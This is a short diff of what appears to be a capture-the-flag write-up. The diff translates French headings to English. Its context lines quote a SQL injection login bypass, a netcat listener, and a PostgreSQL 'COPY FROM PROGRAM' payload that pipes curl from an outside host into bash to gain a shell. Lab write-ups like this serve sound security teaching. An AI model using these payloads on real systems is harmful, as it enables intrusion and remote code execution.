@@ -137,7 +137,7 @@ A SQL error appears, indicating a PostgreSQL backend using `pg_query`.
 
 ### **Exploitation**
 
-Testez un payload d'injection classique :
+Test a classic injection payload:
 
 ```vbnet
 username: ' OR 1=1-- -  
@@ -187,7 +187,7 @@ Run an HTTP server:
 python3 -m http.server 80
 ```
 
-Configurez un listener :
+Configure a listener:
 
 ```bash
 nc -nvlp 443
@@ -203,7 +203,7 @@ username=';COPY cmd_exec FROM PROGRAM 'curl http://10.10.14.3/ | bash';-- -&pass
 
 <figure><img src="../../../.gitbook/assets/image (1049).png" alt=""><figcaption></figcaption></figure>
 
-#### **Stabilisation du Terminal**
+#### **Terminal Stabilization**
 
 To make the shell interactive and comfortable:
 
